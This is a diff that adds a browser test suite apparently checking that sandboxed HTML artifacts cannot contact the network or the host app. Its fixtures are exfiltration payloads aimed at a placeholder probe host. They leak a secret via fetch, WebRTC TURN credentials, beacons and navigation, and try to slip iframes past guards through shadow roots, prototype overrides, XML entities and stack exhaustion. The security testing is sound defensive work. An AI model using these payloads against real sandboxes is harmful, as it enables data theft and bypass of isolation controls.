@@ -1,0 +1,343 @@
+import { artifactDocument } from "@t3tools/tasks-contracts/artifactDocument";
+import { ArtifactId, type ArtifactVersion } from "@t3tools/tasks-contracts/v1";
+import { ArtifactFrame } from "@t3tools/tasks-web/artifactFrame";
+import { describe, expect, it, vi } from "vite-plus/test";
+import { commands } from "vite-plus/test/browser";
+
+import { ENVIRONMENT_ID } from "../../test/fakeEnvironment";
+import { render } from "../../test/render";
+
+const LOOPBACK = "127.0.0.1";
+
+async function openProbe() {
+  const { port, udpPort } = await commands.openNetworkProbe();
+  const origin = `${LOOPBACK}:${port}`;
+  return {
+    origin,
+    /** The page with its placeholders pointed at this probe. */
+    aim: (content: string) =>
+      content.replaceAll("UDP_PROBE", `${LOOPBACK}:${udpPort}`).replaceAll("PROBE", origin),
+    read: () => commands.readNetworkProbe(port),
+    [Symbol.asyncDispose]: () => commands.closeNetworkProbe(port),
+  };
+}
+
+const versionOf = (content: string): ArtifactVersion => ({
+  artifactId: ArtifactId.make("artifact-1"),
+  version: 1,
+  content,
+  data: '{"secret":"s3cret"}',
+  state: null,
+  summary: "",
+  author: { kind: "bot", id: "bot:1", name: "Growth" },
+  assets: [],
+  createdAt: "2026-12-01T00:00:00.000Z",
+});
+
+/** Runs the page in the real frame until it says it is done, then proves the probe was listening. */
+async function hitsOf(content: string) {
+  await using probe = await openProbe();
+  const onState = vi.fn<(patch: Record<string, unknown>) => void>();
+  await using _screen = await render(
+    <div style={{ display: "flex", width: 400, height: 300 }}>
+      <ArtifactFrame
+        environmentId={ENVIRONMENT_ID}
+        title="Page"
+        kind="html"
+        page={{ version: versionOf(probe.aim(content)), assets: {} }}
+        annotating={false}
+        onState={onState}
+        onLink={() => {}}
+        onPick={() => {}}
+        onEscape={() => {}}
+      />
+    </div>,
+  );
+  await vi.waitFor(() => expect(onState).toHaveBeenCalled(), { timeout: 10_000 });
+  // The app itself can reach it, so silence before this is the page's own.
+  const before = await probe.read();
+  await fetch(`http://${probe.origin}/control`);
+  const after = await probe.read();
+  expect(after.requests).toContain("/control");
+  await callOut();
+  return {
+    connections: before.connections,
+    packets: (await probe.read()).packets,
+    requests: after.requests.filter((url) => url !== "/control"),
+    reported: onState.mock.calls[0]?.[0],
+  };
+}
+
+const MARKUP = `
+<link rel="stylesheet" href="http://PROBE/link-stylesheet">
+<link rel="preload" as="image" href="http://PROBE/link-preload">
+<link rel="modulepreload" href="http://PROBE/link-modulepreload">
+<link rel="prefetch" href="http://PROBE/link-prefetch">
+<link rel="icon" href="http://PROBE/link-icon">
+<link rel="manifest" href="http://PROBE/link-manifest">
+<style>
+  @import url("http://PROBE/css-import");
+  @font-face { font-family: probe; src: url("http://PROBE/css-font"); }
+  body { background-image: url("http://PROBE/css-background"); font-family: probe; }
+</style>
+<script src="http://PROBE/script"></script>
+<script type="module" src="http://PROBE/script-module"></script>
+<img src="http://PROBE/img" srcset="http://PROBE/img-srcset 1x">
+<picture><source srcset="http://PROBE/picture"><img src="http://PROBE/picture-img"></picture>
+<video src="http://PROBE/video" poster="http://PROBE/poster" autoplay></video>
+<audio src="http://PROBE/audio" autoplay></audio>
+<svg><image href="http://PROBE/svg-image" width="10" height="10"/><use href="http://PROBE/svg-use#a"/></svg>
+<input type="image" src="http://PROBE/input-image">
+<iframe src="http://PROBE/iframe"></iframe>
+<object data="http://PROBE/object"></object>
+<embed src="http://PROBE/embed">
+<iframe srcdoc="<script>fetch('http://PROBE/nested-fetch')</script><img src='http://PROBE/nested-img'>"></iframe>
+<p>text</p>`;
+
+const SCRIPT = `<script>
+addEventListener("load", async () => {
+  const settled = [];
+  const attempt = (name, run) =>
+    settled.push(
+      Promise.resolve()
+        .then(run)
+        .then(() => [name, "sent"], () => [name, "refused"]),
+    );
+  const failing = (target, ok) =>
+    new Promise((resolve, reject) => {
+      target.addEventListener(ok, resolve);
+      target.addEventListener("error", reject);
+    });
+  const url = (path) => "http://PROBE/" + path;
+  attempt("fetch", () => fetch(url("fetch?" + upArtifact.data.secret)));
+  attempt("fetch-no-cors", () => fetch(url("fetch-no-cors"), { mode: "no-cors", keepalive: true }));
+  attempt("xhr", () => {
+    const request = new XMLHttpRequest();
+    const done = failing(request, "load");
+    request.open("GET", url("xhr"));
+    request.send();
+    return done;
+  });
+  attempt("websocket", () => failing(new WebSocket("ws://PROBE/websocket"), "open"));
+  attempt("eventsource", () => failing(new EventSource(url("eventsource")), "open"));
+  attempt("import", () => import(url("import")));
+  attempt("image", () => {
+    const image = new Image();
+    const done = failing(image, "load");
+    image.src = url("image");
+    return done;
+  });
+  attempt("script", () => {
+    const script = document.createElement("script");
+    const done = failing(script, "load");
+    script.src = url("script-element");
+    document.head.append(script);
+    return done;
+  });
+  attempt("worker", () => {
+    const code = "importScripts('" + url("worker-import") + "');postMessage(1)";
+    return failing(new Worker(URL.createObjectURL(new Blob([code]))), "message");
+  });
+  attempt("webrtc", () => {
+    new RTCPeerConnection({ iceServers: [{ urls: "stun:UDP_PROBE" }] });
+  });
+  attempt("app", () => parent.parent.document.title);
+  attempt("cookie", () => document.cookie);
+  attempt("storage", () => localStorage.length);
+  attempt("popup", () => {
+    if (!open(url("popup"))) throw new Error("blocked");
+  });
+  navigator.sendBeacon(url("beacon"), "x");
+  upArtifact.setState(Object.fromEntries(await Promise.all(settled)));
+});
+</script>`;
+
+const leaving = (script: string) =>
+  `<a id="link" href="http://PROBE/link" ping="http://PROBE/ping">out</a>
+   <a id="blank" href="http://PROBE/blank" target="_blank">out</a>
+   <a id="file" href="http://PROBE/download" download>out</a>
+   <form id="form" action="http://PROBE/form"><input name="secret" value="s3cret"></form>
+   <script>addEventListener("load", () => { try { ${script} } catch {} upArtifact.setState({ tried: true }); });</script>`;
+
+/** What a frame would run: it asks a TURN server, which gets the secret as the user name. */
+const CALL_OUT = `<script>
+  const peer = new RTCPeerConnection({
+    iceServers: [{ urls: "turn:UDP_PROBE?transport=udp", username: "s3cret", credential: "x" }],
+  });
+  peer.createDataChannel("out");
+  peer.createOffer().then((offer) => peer.setLocalDescription(offer));
+</script>`;
+
+/** Adds that frame by script. The name is in two parts, as a page that hides it would write it. */
+const ADD_FRAME = `
+  const markup = ${JSON.stringify(CALL_OUT).replaceAll("</", "<\\/")};
+  const addFrame = (place) => {
+    const frame = document.createElement("iframe");
+    frame["src" + "doc"] = markup;
+    place.append(frame);
+  };
+  // The same frame out of an XML entity, where the name is spelled as a character reference.
+  const addXmlFrame = (place) => {
+    const text = (value) => value.replace(/[&<"]/g, (sign) => "&#" + sign.charCodeAt(0) + ";");
+    const frame = '<iframe xmlns="http://www.w3.org/1999/xhtml" NAME="' + text(markup) + '"/>';
+    const entity = text(frame).replace("NAME", "&#115;rcdoc");
+    const xml = new DOMParser().parseFromString(
+      '<!DOCTYPE r [<!ENTITY e "' + entity + '">]><r>&e;</r>', "application/xml");
+    place.append(document.importNode(xml.querySelector("iframe"), true));
+  };
+  const addDiv = () => document.body.appendChild(document.createElement("div"));`;
+
+/** Shadow roots that the page gets without the guard seeing them. */
+const CLONED_ROOT = `
+  const host = document.createElement("div");
+  host.attachShadow({ mode: "open", clonable: true });
+  const root = document.body.appendChild(host.cloneNode(true)).shadowRoot;`;
+const MARKUP_ROOT = `
+  const host = addDiv();
+  host.setHTML('<div><template shadowroot' + 'mode="open"><p></p></template></div>', { sanitizer: {} });
+  const root = host.firstChild.shadowRoot;`;
+/** Attaches roots with less and less stack left, then keeps one that a frame stays in. */
+const STARVED_ROOT = `
+  const hosts = [];
+  const attach = (host) => host.attachShadow({ mode: "open" });
+  for (let step = 0; step < 6; step++) {
+    let left = 2000;
+    const spare = Array.from({ length: left }, () => document.createElement("div"));
+    const spend = (host, ...rest) => attach(host);
+    const dive = () => {
+      try { dive(); } catch { if (left > 0) spend(spare[--left], ...new Array(step)); }
+    };
+    dive();
+    hosts.push(...spare.filter((host) => host.shadowRoot));
+  }
+  for (const host of hosts) {
+    document.body.append(host);
+    host.shadowRoot.append(document.createElement("iframe"));
+  }
+  const useRoot = (add) => queueMicrotask(() => queueMicrotask(() => {
+    const [kept, ...others] = hosts.filter((host) => host.shadowRoot.querySelector("iframe"));
+    for (const host of others) host.remove();
+    if (kept) add(kept.shadowRoot);
+  }));`;
+
+const FRAMES = [
+  ["a frame", `addFrame(document.body);`],
+  [
+    "a frame, after replacing what could remove it",
+    `Document.prototype.querySelectorAll = () => [];
+     Element.prototype.remove = Element.prototype.replaceChildren = () => {};
+     NodeList.prototype[Symbol.iterator] = function* () {};
+     String.prototype.includes = () => false;
+     Reflect.apply = () => {};
+     addFrame(document.body);`,
+  ],
+  [
+    "a frame in a closed shadow root nobody watches",
+    `MutationObserver.prototype.observe = () => {};
+     const root = document.body.appendChild(document.createElement("div")).attachShadow({ mode: "closed" });
+     addFrame(root);`,
+  ],
+  [
+    "a frame in a shadow root made from markup",
+    `const host = document.body.appendChild(document.createElement("div"));
+     window.fromInside = (node) => addFrame(node.parentNode);
+     host.setHTMLUnsafe('<p><template shadowroot' + 'mode="closed"><img src="data:," onerror="fromInside(this)"></template></p>');`,
+  ],
+  [
+    "a frame written as markup",
+    `document.body.insertAdjacentHTML("beforeend", '<iframe src' + 'doc="' + markup.replaceAll('"', "&quot;") + '"></iframe>');`,
+  ],
+  ["a frame out of an XML entity", `addXmlFrame(document.body);`],
+  ["a frame in a copied shadow root", `${CLONED_ROOT} addFrame(root);`],
+  ["an XML frame in a copied shadow root", `${CLONED_ROOT} addXmlFrame(root);`],
+  ["a frame in a shadow root from sanitized markup", `${MARKUP_ROOT} addFrame(root);`],
+  ["an XML frame in a shadow root from sanitized markup", `${MARKUP_ROOT} addXmlFrame(root);`],
+  ["a frame in a shadow root made on the last of the stack", `${STARVED_ROOT} useRoot(addFrame);`],
+  [
+    "an XML frame in a shadow root made on the last of the stack",
+    `${STARVED_ROOT} useRoot(addXmlFrame);`,
+  ],
+] as const;
+
+/** The page's own document in a bare frame, as a browser that has no Trusted Types runs it. */
+async function packetsWithoutTrustedTypes(content: string) {
+  await using probe = await openProbe();
+  const { version, data, state } = versionOf("");
+  const source = artifactDocument({
+    version,
+    data,
+    state,
+    content: probe.aim(content),
+    assets: {},
+    theme: { appearance: "light", variables: {} },
+  });
+  const enforced = "; require-trusted-types-for 'script'; trusted-types default";
+  expect(source).toContain(enforced);
+  const reported = Promise.withResolvers<void>();
+  using _listener = listen((message) => {
+    if (message?.upArtifact === "state") reported.resolve();
+  });
+  await using _screen = await render(
+    <iframe title="Page" sandbox="allow-scripts" srcDoc={source.replace(enforced, "")} />,
+  );
+  await reported.promise;
+  await callOut();
+  return (await probe.read()).packets;
+}
+
+function listen(onMessage: (message: { readonly upArtifact?: string } | null) => void) {
+  const listener = (event: MessageEvent) => onMessage(event.data);
+  window.addEventListener("message", listener);
+  return { [Symbol.dispose]: () => window.removeEventListener("message", listener) };
+}
+
+/** The same frame made by the app gets through. It starts last, so an earlier one had its time. */
+async function callOut() {
+  await using control = await openProbe();
+  await using _screen = await render(
+    <iframe title="Control" sandbox="allow-scripts" srcDoc={control.aim(CALL_OUT)} />,
+  );
+  await vi.waitFor(async () => expect((await control.read()).packets).toBeGreaterThan(0), {
+    timeout: 10_000,
+  });
+}
+
+describe("an artifact's page", () => {
+  it("reaches neither the network nor the app, whatever it tries", async () => {
+    const hits = await hitsOf(MARKUP + SCRIPT);
+    expect(hits.requests).toEqual([]);
+    expect(hits.connections).toBe(0);
+    expect(hits.packets).toBe(0);
+    expect(Object.values(hits.reported ?? {})).not.toContain("sent");
+    expect(Object.keys(hits.reported ?? {})).toHaveLength(14);
+  });
+
+  it.each([
+    ["its own address", `location.href = "http://PROBE/location?" + upArtifact.data.secret`],
+    ["the holder of its policy", `parent.location.href = "http://PROBE/parent"`],
+    ["the whole app", `top.location.href = "http://PROBE/top"`],
+    ["a link", `document.getElementById("link").click()`],
+    [
+      "a link the page handles first",
+      `const link = document.getElementById("link"); link.addEventListener("click", (event) => event.stopImmediatePropagation()); link.click()`,
+    ],
+    ["a new window", `document.getElementById("blank").click()`],
+    ["a download", `document.getElementById("file").click()`],
+    ["a form", `document.getElementById("form").submit()`],
+    [
+      "a refresh",
+      `document.head.insertAdjacentHTML("beforeend", '<meta http-equiv="refresh" content="0;url=http://PROBE/refresh">')`,
+    ],
+  ])("carries nothing out by %s", async (_name, script) => {
+    const hits = await hitsOf(leaving(script));
+    expect(hits).toMatchObject({ connections: 0, packets: 0, requests: [] });
+  });
+
+  it.each(FRAMES)("calls nobody from %s", async (_name, script) => {
+    const content = `<p>text</p><script>${ADD_FRAME}
+      try { ${script} } catch {}
+      upArtifact.setState({ tried: true });</script>`;
+    expect(await hitsOf(content)).toMatchObject({ connections: 0, packets: 0, requests: [] });
+    expect(await packetsWithoutTrustedTypes(content)).toBe(0);
+  });
+});
